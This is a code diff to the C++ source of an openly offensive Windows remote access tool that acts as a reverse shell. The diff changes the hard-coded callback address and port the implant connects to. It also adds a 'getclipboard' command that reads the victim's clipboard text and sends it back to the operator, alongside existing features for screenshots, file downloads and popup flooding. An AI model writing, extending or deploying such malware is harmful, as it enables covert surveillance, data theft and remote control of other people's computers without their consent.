@@ -33,7 +33,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.35");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.24");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -65,6 +65,7 @@ int main() {
     banner += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
     banner += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
     banner += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
+    banner += reset + "getclipboard - get the current clipboard of target user.\r\n";
     banner += reset + "show cmd - List this command pannel\r\n";
     banner += reset + "exit     - Terminate the connection\r\n";
     banner += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -290,6 +291,7 @@ int main() {
             avalCommands += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
             avalCommands += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
             avalCommands += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
+            avalCommands += reset + "getclipboard - get the current clipboard of target user.\r\n";
             avalCommands += reset + "show cmd - List this command pannel\r\n";
             avalCommands += reset + "exit     - Terminate the connection\r\n";
             avalCommands += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -383,6 +385,31 @@ int main() {
 
             send(sock, statusMsg.c_str(), statusMsg.length(), 0);
             string prompt = returnPrompt();
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
+        if (cleanCommand == "getclipboard") {
+            string statusMsg = "";
+            string prompt = returnPrompt();
+
+            OpenClipboard(NULL);
+            HANDLE hdata = GetClipboardData(CF_TEXT);
+
+            if (hdata == NULL) {
+                statusMsg = "[-] Clipboard empty or not text\r\n";
+                send(sock, statusMsg.c_str(), statusMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            LPVOID locked = GlobalLock(hdata);
+            char* text = static_cast<char*>(locked);
+
+            GlobalUnlock(hdata);
+            CloseClipboard();
+
+            send(sock, std::string(text).c_str(), std::string(text).length(), 0);
             send(sock, prompt.c_str(), prompt.length(), 0);
             continue;
         }
